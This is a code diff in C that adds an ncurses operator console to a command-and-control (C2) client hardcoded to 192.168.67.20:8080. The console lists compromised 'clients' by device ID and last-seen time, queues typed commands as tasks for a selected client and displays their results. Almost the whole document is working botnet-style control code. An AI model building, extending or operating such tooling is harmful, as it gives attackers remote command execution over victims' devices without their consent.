@@ -7,6 +7,9 @@
 #include <inttypes.h>
 #include <arpa/inet.h>
 #include <sys/socket.h>
+#include <ncurses.h>
+
+#define MAX_CLIENTS 1024
 
 int create_c2_connection(struct in_addr c2_ip, uint16_t c2_port) {
 
@@ -144,6 +147,282 @@ unsigned char *list_task_results(struct in_addr c2_ip, uint16_t c2_port, uint64_
 
 }
 
-int main(){
+struct ClientEntry {
+	uint64_t device_id;
+	long last_seen;
+	long seconds_since_last_seen;
+};
+
+size_t parse_clients(const unsigned char *response_body, size_t response_body_length, struct ClientEntry *clients, size_t maximum_clients) {
+
+	size_t client_count = 0;
+	size_t position = 0;
+
+	while (position < response_body_length && client_count < maximum_clients) {
+
+		size_t line_start = position;
+		while (position < response_body_length && response_body[position] != '\n') {
+			position++;
+		}
+
+		char line[128];
+		size_t line_length = position - line_start;
+		if (line_length > sizeof(line) - 1) {
+			line_length = sizeof(line) - 1;
+		}
+		memcpy(line, response_body + line_start, line_length);
+		line[line_length] = 0;
+		if (position < response_body_length) {
+			position++;
+		}
+
+		struct ClientEntry entry;
+		if (sscanf(line, "%" SCNx64 " %ld %ld", &entry.device_id, &entry.last_seen, &entry.seconds_since_last_seen) == 3) {
+			clients[client_count] = entry;
+			client_count++;
+		}
+	}
+
+	return client_count;
+
+}
+
+void draw_results(const unsigned char *results, size_t results_length, int start_row, int end_row, int screen_columns) {
+
+	const char *text = (const char *)results;
+	int characters_per_line = screen_columns - 1;
+	if (characters_per_line < 1) {
+		return;
+	}
+
+	int total_lines = 0;
+	for (size_t i = 0; i < results_length; i++) {
+		if (text[i] == '\n') {
+			total_lines++;
+		}
+	}
+	if (results_length > 0 && text[results_length - 1] != '\n') {
+		total_lines++;
+	}
+
+	int lines_to_skip = total_lines - (end_row - start_row + 1);
+	if (lines_to_skip < 0) {
+		lines_to_skip = 0;
+	}
+
+	size_t position = 0;
+	while (lines_to_skip > 0 && position < results_length) {
+		while (position < results_length && text[position] != '\n') {
+			position++;
+		}
+		position++;
+		lines_to_skip--;
+	}
+
+	int row = start_row;
+	while (row <= end_row && position < results_length) {
+		size_t line_end = position;
+		while (line_end < results_length && text[line_end] != '\n') {
+			line_end++;
+		}
+		int characters_to_print = (int)(line_end - position);
+		if (characters_to_print > characters_per_line) {
+			characters_to_print = characters_per_line;
+		}
+		if (characters_to_print > 0) {
+			mvprintw(row, 0, "%.*s", characters_to_print, text + position);
+		}
+		position = line_end + 1;
+		row++;
+	}
+
+}
+
+void draw_screen(const struct ClientEntry *clients, size_t client_count, size_t selected_client, size_t *first_visible_client, const char *input_command, const unsigned char *results, size_t results_length, int c2_unreachable) {
+
+	int screen_rows = 0;
+	int screen_columns = 0;
+	getmaxyx(stdscr, screen_rows, screen_columns);
+
+	erase();
+
+	if (c2_unreachable) {
+		mvprintw(0, 0, "clients (%zu) - c2 unreachable:", client_count);
+	} else {
+		mvprintw(0, 0, "clients (%zu):", client_count);
+	}
+
+	int client_area_rows = screen_rows / 2;
+	if (client_area_rows < 1) {
+		client_area_rows = 1;
+	}
+	size_t visible_clients = client_count;
+	if (visible_clients > (size_t)client_area_rows) {
+		visible_clients = (size_t)client_area_rows;
+	}
+	if (visible_clients < client_count && *first_visible_client + visible_clients > client_count) {
+		*first_visible_client = client_count - visible_clients;
+	}
+	if (*first_visible_client > client_count) {
+		*first_visible_client = client_count;
+	}
+	if (visible_clients > 0) {
+		if (selected_client < *first_visible_client) {
+			*first_visible_client = selected_client;
+		}
+		if (selected_client >= *first_visible_client + visible_clients) {
+			*first_visible_client = selected_client + 1 - visible_clients;
+		}
+	}
+
+	for (size_t i = 0; i < visible_clients; i++) {
+		size_t client_index = *first_visible_client + i;
+		if (client_index == selected_client) {
+			attron(A_REVERSE);
+		}
+		mvprintw(1 + (int)i, 0, "%016" PRIx64 "  %lds ago", clients[client_index].device_id, clients[client_index].seconds_since_last_seen);
+		if (client_index == selected_client) {
+			attroff(A_REVERSE);
+		}
+	}
+
+	int results_header_row = 2 + (int)visible_clients;
+	if (client_count > 0) {
+		mvprintw(results_header_row, 0, "results of %016" PRIx64 ":", clients[selected_client].device_id);
+	} else {
+		mvprintw(results_header_row, 0, "results:");
+	}
+
+	int results_start_row = results_header_row + 1;
+	int results_end_row = screen_rows - 3;
+	if (results_start_row <= results_end_row && results != NULL) {
+		draw_results(results, results_length, results_start_row, results_end_row, screen_columns);
+	}
+
+	int command_columns = screen_columns - 6;
+	if (command_columns < 0) {
+		command_columns = 0;
+	}
+	mvprintw(screen_rows - 2, 0, "cmd> %.*s", command_columns, input_command);
+	mvprintw(screen_rows - 1, 0, "up/down: select client, enter: send command, ctrl-c: quit");
+
+	refresh();
+
+}
+
+int run_tui(struct in_addr c2_ip, uint16_t c2_port) {
+
+	initscr();
+	raw();
+	noecho();
+	keypad(stdscr, TRUE);
+	timeout(3000);
+	curs_set(0);
+
+	struct ClientEntry clients[MAX_CLIENTS];
+	size_t client_count = 0;
+	size_t selected_client = 0;
+	size_t first_visible_client = 0;
+	char input_command[1024] = {0};
+	unsigned char *results = NULL;
+	size_t results_length = 0;
+	int c2_unreachable = 0;
+	int refresh_needed = 1;
+	int running = 1;
+
+	while (running) {
+
+		if (refresh_needed) {
+
+			refresh_needed = 0;
+			size_t response_body_length = 0;
+			unsigned char *response_body = list_clients(c2_ip, c2_port, &response_body_length);
+			if (response_body == NULL) {
+				c2_unreachable = 1;
+			} else {
+				c2_unreachable = 0;
+				client_count = parse_clients(response_body, response_body_length, clients, MAX_CLIENTS);
+				free(response_body);
+			}
+
+			if (selected_client >= client_count) {
+				selected_client = client_count > 0 ? client_count - 1 : 0;
+				first_visible_client = 0;
+			}
+
+			free(results);
+			results = NULL;
+			results_length = 0;
+			if (client_count > 0) {
+				results = list_task_results(c2_ip, c2_port, clients[selected_client].device_id, &results_length);
+			}
+		}
+
+		draw_screen(clients, client_count, selected_client, &first_visible_client, input_command, results, results_length, c2_unreachable);
+
+		int key = getch();
+		if (key == 3) {
+			running = 0;
+		}
+		else if (key == KEY_UP) {
+			if (selected_client > 0) {
+				selected_client--;
+			}
+			refresh_needed = 1;
+		}
+		else if (key == KEY_DOWN) {
+			if (selected_client + 1 < client_count) {
+				selected_client++;
+			}
+			refresh_needed = 1;
+		}
+		else if (key == KEY_BACKSPACE || key == 127 || key == 8) {
+			size_t command_length = strlen(input_command);
+			if (command_length > 0) {
+				input_command[command_length - 1] = 0;
+			}
+		}
+		else if (key == '\n' || key == '\r' || key == KEY_ENTER) {
+			if (client_count > 0 && input_command[0] != 0) {
+				size_t response_body_length = 0;
+				unsigned char *response_body = create_task(c2_ip, c2_port, clients[selected_client].device_id, (const unsigned char *)input_command, strlen(input_command), &response_body_length);
+				if (response_body == NULL) {
+					c2_unreachable = 1;
+				} else {
+					c2_unreachable = 0;
+					free(response_body);
+				}
+				input_command[0] = 0;
+			}
+			else if (input_command[0] == 0) {
+				refresh_needed = 1;
+			}
+		}
+		else if (key >= 32 && key < 127) {
+			size_t command_length = strlen(input_command);
+			if (command_length + 1 < sizeof(input_command)) {
+				input_command[command_length] = (char)key;
+				input_command[command_length + 1] = 0;
+			}
+		}
+
+		if (key == ERR) {
+			refresh_needed = 1;
+		}
+	}
+
+	free(results);
+	endwin();
+
 	return 0;
+
+}
+
+int main() {
+
+	struct in_addr c2_ip;
+	inet_pton(AF_INET, "192.168.67.20", &c2_ip);
+
+	return run_tui(c2_ip, 8080);
+
 }
